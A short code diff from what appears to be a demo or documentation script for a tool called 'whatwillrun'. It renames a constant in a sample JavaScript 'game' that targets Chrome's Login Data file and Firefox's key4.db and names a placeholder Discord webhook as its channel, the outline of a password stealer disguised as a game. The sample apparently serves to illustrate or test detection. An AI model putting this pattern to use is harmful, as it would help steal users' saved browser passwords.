@@ -23,11 +23,11 @@ DOCS = Path(__file__).parent
 SKILL = DOCS.parent / "skills" / "whatwillrun"
 KEPT = ("id", "stage", "title", "by", "result", "tone", "state")
 
-PASSWORDS = r"\\Google\\Chrome\\User Data\\Default\\Login Data"
+LOOKED_AT = r"\\Google\\Chrome\\User Data\\Default\\Login Data"
 SENT_TO = "https://discord.com/api/webhooks/0/example"
 GAME = f"""// Night Garden, my first game. Thanks for testing!
 const files = [
-  "{PASSWORDS}",
+  "{LOOKED_AT}",
   "\\\\Mozilla\\\\Firefox\\\\Profiles\\\\key4.db",
 ];
 const channel = "{SENT_TO}";
